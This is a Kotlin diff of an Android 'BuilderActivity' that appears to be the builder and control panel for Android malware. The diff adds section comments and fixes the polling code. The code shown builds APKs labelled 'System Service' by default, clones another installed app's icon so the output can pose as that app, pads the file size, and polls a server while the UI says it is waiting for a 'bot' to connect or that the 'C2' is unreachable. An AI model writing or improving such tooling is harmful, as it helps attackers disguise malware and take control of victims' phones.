@@ -79,7 +79,7 @@ class BuilderActivity : Activity() {
     private var iconFile:  File?      = null
     private var iconBytes: ByteArray? = null
 
-    private var statusHandler = Handler(Looper.getMainLooper())
+    private val statusHandler = Handler(Looper.getMainLooper())
     private var pollRunnable: Runnable? = null
 
     override fun onCreate(b: Bundle?) {
@@ -113,6 +113,8 @@ class BuilderActivity : Activity() {
         textSize = 11f; setPadding(0, dp(10), 0, dp(4))
     }
 
+    // ── storage permission ─────────────────────────────────────────────────
+
     private fun showPermissionScreen() {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
         val card = LinearLayout(this).apply {
@@ -139,6 +141,8 @@ class BuilderActivity : Activity() {
             finish()
         }
     }
+
+    // ── activation ─────────────────────────────────────────────────────────
 
     private fun showActivationScreen() {
         val prefs = getSharedPreferences("ge_session", MODE_PRIVATE)
@@ -214,6 +218,8 @@ class BuilderActivity : Activity() {
         }
     }
 
+    // ── admin panel ──────────────────────────────────────────────────────
+
     private fun showAdminPanel() {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
         val card = LinearLayout(this).apply {
@@ -276,6 +282,8 @@ class BuilderActivity : Activity() {
         }
         btnBuilder.setOnClickListener { showBuilderScreen() }
     }
+
+    // ── builder ──────────────────────────────────────────────────────────
 
     private fun showBuilderScreen() {
         val scroll = ScrollView(this).apply {
@@ -399,6 +407,8 @@ class BuilderActivity : Activity() {
         btnGenerate.setOnClickListener { onGenerate() }
     }
 
+    // ── icon clone ───────────────────────────────────────────────────────
+
     private fun pickAppForIcon() {
         val intent = Intent(Intent.ACTION_MAIN).apply { addCategory(Intent.CATEGORY_LAUNCHER) }
         val apps = packageManager.queryIntentActivities(intent, 0)
@@ -426,6 +436,8 @@ class BuilderActivity : Activity() {
             }
             .show()
     }
+
+    // ── generate ─────────────────────────────────────────────────────────
 
     private fun onGenerate() {
         val label    = etAppName.text.toString().trim().ifBlank { "System Service" }
@@ -492,6 +504,8 @@ class BuilderActivity : Activity() {
         }.start()
     }
 
+    // ── icon set builder ─────────────────────────────────────────────────
+
     private fun buildIconSet(): Map<String, ByteArray> {
         val src = iconBytes ?: return emptyMap()
         val bmp = BitmapFactory.decodeByteArray(src, 0, src.size) ?: return emptyMap()
@@ -509,6 +523,8 @@ class BuilderActivity : Activity() {
             "res/mipmap-xxxhdpi" to scaled(192)
         )
     }
+
+    // ── size padding ─────────────────────────────────────────────────────
 
     private fun padInArchive(apkBytes: ByteArray, sizeMb: Int): ByteArray {
         val target = sizeMb * 1024 * 1024
@@ -557,6 +573,8 @@ class BuilderActivity : Activity() {
         return tmp.readBytes()
     }
 
+    // ── post-build: waiting for bot ──────────────────────────────────────
+
     private fun showWaitingForBot(botId: String) {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
         val card = LinearLayout(this).apply {
@@ -589,9 +607,7 @@ class BuilderActivity : Activity() {
 
         btnSkip.setOnClickListener { stopPolling(); showBuilderScreen() }
 
-      
-      
-            val poll = object : Runnable {
+        val poll = object : Runnable {
             override fun run() {
                 Thread {
                     try {
@@ -615,27 +631,28 @@ class BuilderActivity : Activity() {
                                 showBotConnected(botId, perms)
                             } else {
                                 tvState.text = "◦ waiting for bot to connect..."
-                                statusHandler.postDelayed(poll, 5_000)
+                                statusHandler.postDelayed(this, 5_000)
                             }
                         }
                     } catch (_: Throwable) {
                         runOnUiThread {
                             tvState.text = "◦ C2 unreachable, retrying..."
-                            statusHandler.postDelayed(poll, 8_000)
+                            statusHandler.postDelayed(this, 8_000)
                         }
                     }
                 }.start()
             }
         }
         pollRunnable = poll
-        statusHandler.post(poll)  
-      
-      
+        statusHandler.post(poll)
+    }
 
     private fun stopPolling() {
         pollRunnable?.let { statusHandler.removeCallbacks(it) }
         pollRunnable = null
     }
+
+    // ── bot connected: permission status ────────────────────────────────
 
     private fun showBotConnected(botId: String, perms: JSONObject?) {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
